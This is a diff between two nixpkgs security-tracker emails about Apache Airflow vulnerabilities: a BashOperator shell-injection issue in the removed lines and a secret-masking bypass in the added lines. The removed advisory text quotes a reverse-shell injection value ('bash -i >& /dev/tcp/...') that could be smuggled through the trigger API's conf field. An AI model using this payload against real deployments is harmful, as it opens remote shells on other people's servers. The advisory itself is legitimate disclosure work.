@@ -1,30 +1,49 @@
 From: "nixpkgs-security-tracker" <nixpkgs-security-tracker@users.noreply.github.com>
 To: nixpkgs@nixlore.dev
-Subject: =?utf-8?q?Apache_Airflow:_BashOperator_Jinja2_injection_via_dag=5Frun.con?= =?utf-8?q?f_=E2=80=94_low-privilege_user_pattern?=
-Date: Tue, 02 Jun 2026 07:00:50 +0000
-Message-ID: <527009@nixpkgs.nixlore.dev>
+Subject: Apache Airflow: Rendered template truncation bypasses nested sensitive-key masking
+Date: Tue, 02 Jun 2026 07:01:14 +0000
+Message-ID: <527010@nixpkgs.nixlore.dev>
 List-Id: <nixpkgs.nixlore.dev>
-X-GitHub-URL: https://github.com/NixOS/nixpkgs/issues/527009
+X-GitHub-URL: https://github.com/NixOS/nixpkgs/issues/527010
 X-GitHub-Login: nixpkgs-security-tracker
 MIME-Version: 1.0
 Content-Type: text/plain; charset=UTF-8
 Content-Transfer-Encoding: 8bit
 
-- [CVE-2026-42252](https://nvd.nist.gov/vuln/detail/CVE-2026-42252)
-- [Nixpkgs security tracker issue](https://tracker.security.nixos.org/issues/NIXPKGS-2026-1825)
+- [CVE-2026-42360](https://nvd.nist.gov/vuln/detail/CVE-2026-42360)
+- [Nixpkgs security tracker issue](https://tracker.security.nixos.org/issues/NIXPKGS-2026-1826)
 - affected package maintainers: cc @taranarmo
 
 ## Description
 
-Apache Airflow's official documentation at `core-concepts/dag-run.html` ("Passing Parameters when triggering Dags") showed a verbatim `BashOperator(bash_command="echo value: {{ dag_run.conf['conf1'] }}")` example without any quoting / sanitization warning. Dag authors who copied the pattern verbatim into deployments where users had `Dag.can_trigger` permission on the affected Dag (typical multi-team deployments, hosted offerings exposing a trigger API) could be exposed to shell-metacharacter injection via the `conf` field of the trigger API: an authenticated trigger user could supply `"; bash -i >& /dev/tcp/.../9999 0>&1; #"` as a `conf` value and reach an `os.exec` on the worker. This CVE covers the documentation correction in `apache/airflow` PR 64129 — the pattern in the docs example now includes explicit shell-quoting and a safety caveat. Affects deployments whose Dag code was modeled on the pre-correction docs example. Same class as the prior CVE-2025-50213 and CVE-2025-27018 documentation-pattern fixes. Users are advised to upgrade to `apache-airflow` 3.2.2 or later to pick up the corrected documentation shipped with the release.
+A bug in Apache Airflow's rendered-template field handling caused nested sensitive-key masking (e.g. nested `password` / `token` / `secret` / `api_key` keys inside a JSON template structure) to be bypassed when the rendered field exceeded `[core] max_templated_field_length`: Airflow stringified the structure before redaction, losing the nested key context, and persisted the plaintext value into `rendered_fields`. An authenticated UI/API user with permission to read rendered template fields could harvest secret values intended to be masked. Affects deployments where Dag authors pass structured JSON to operators with nested sensitive keys. This is a variant of `CWE-200` previously addressed for the user-registered `mask_secret()` patterns in CVE-2025-68438; that fix did not cover the nested sensitive-keyword allowlist. Users who already upgraded for CVE-2025-68438 should additionally upgrade to `apache-airflow` 3.2.2 or later to cover the nested-key path.
 
 ## References
 
-- https://github.com/apache/airflow/pull/64129 (`patch`)
-- https://lists.apache.org/thread/8f4sc0rfn154jprmnwtmlst4p9zfw3w7 (`vendor-advisory`)
+- https://github.com/apache/airflow/pull/65906 (`patch`)
+- https://lists.apache.org/thread/obj79bpxnl7r5olz1gsn0g94y88glnl4 (`vendor-advisory`)
+
+**6.5 MEDIUM** | CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N
+- CVSS version (CVSS): 3.1
+- Attack Vector (AV): Network (N)
+- Attack Complexity (AC): Low (L)
+- Privileges Required (PR): Low (L)
+- User Interaction (UI): None (N)
+- Scope (S): Unchanged (U)
+- Confidentiality (C): High (H)
+- Integrity (I): None (N)
+- Availability (A): None (N)
+- Modified Attack Vector (MAV): Network (N)
+- Modified Attack Complexity (MAC): Low (L)
+- Modified Privileges Required (MPR): Low (L)
+- Modified User Interaction (MUI): None (N)
+- Modified Confidentiality (MC): High (H)
+- Modified Scope (MS): Unchanged (U)
+- Modified Integrity (MI): None (N)
+- Modified Availability (MA): None (N)
 
 Affected packages
 - `apache-airflow` (2.7.3@nixos-25.11, 3.2.1@nixos-unstable)
 
 ---
-GitHub: https://github.com/NixOS/nixpkgs/issues/527009
+GitHub: https://github.com/NixOS/nixpkgs/issues/527010
